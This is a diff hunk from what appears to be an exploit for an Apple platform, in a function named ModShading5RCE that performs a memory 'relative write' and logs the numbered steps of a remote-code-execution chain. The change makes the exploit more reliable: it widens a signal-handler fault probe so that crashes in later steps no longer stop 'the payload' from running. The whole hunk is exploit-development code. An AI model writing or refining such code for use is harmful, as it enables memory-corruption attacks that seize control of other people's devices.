@@ -699,19 +699,21 @@ NSString *ModShading5RCE(void) {
     // a probe so a fault returns here instead of killing the process.
     g_tid = (volatile pthread_t)pthread_self();
     g_faults = 0; g_redirects = 0; g_rce_cfd = NULL;
+    // ONE probe covering everything after the verdict.  The previous version
+    // only wrapped the memcpy, so a fault in the string formatting / the
+    // arbitrary view / the payload call itself killed the process ("handler
+    // bail - not inside a probe") and the payload never ran.
     if (sigsetjmp(g_jb, 1) == 0) {
         g_in_probe = 1;
         memcpy(target_ptr, &slot, 8);
-        g_in_probe = 0;
         AvePost(@"112611 RCE: step 3b - relative write completed");
     } else {
-        g_in_probe = 0;
-        AvePost([NSString stringWithFormat:@"112611 RCE: step 3b - relative write FAULTED "
-                  "(sig=%d far=%#llx pc=%#llx)", g_sig, (unsigned long long)g_far,
-                  (unsigned long long)g_pc]);
+        AvePost([NSString stringWithFormat:@"112611 RCE: step 3b - FAULTED "
+                  "(sig=%d far=%#llx pc=%#llx) - continuing", g_sig,
+                  (unsigned long long)g_far, (unsigned long long)g_pc]);
     }
     g_rce_cfd = d0;
-            g_rce_d0bytes = (volatile uintptr_t)d0_bytes;
+    g_rce_d0bytes = (volatile uintptr_t)d0_bytes;
     // Build the string first, then post it: the inline form above needs the
     // message-send bracket closed ("...)]);") and it is easy to get wrong.
     NSString *s4 = [NSString stringWithFormat:
